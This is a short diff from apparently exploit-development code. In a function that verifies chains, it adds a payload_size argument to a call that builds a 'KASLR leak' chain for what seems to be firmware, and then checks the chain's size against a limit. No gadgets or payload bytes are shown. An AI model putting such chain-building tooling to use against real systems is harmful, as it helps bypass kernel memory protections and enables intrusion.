@@ -471,7 +471,8 @@ def verify_chains(fw):
     try:
         from kaslr_leak import build_kaslr_leak
         BUF = N + sn['buf_recv']
-        chain = build_kaslr_leak(N, LC, LK, BUF + 0x50, BUF + 0x1000, BUF + 0x40000)
+        chain = build_kaslr_leak(N, LC, LK, BUF + 0x50, BUF + 0x1000, BUF + 0x40000,
+                                 payload_size=0x1000)
         payload = wrap(chain, BUF)
         _check_chain('KASLR leak', payload)
         if len(payload) > 0x500: f += 1; fails.append(f'KASLR leak too large: {len(payload)} > 1280')
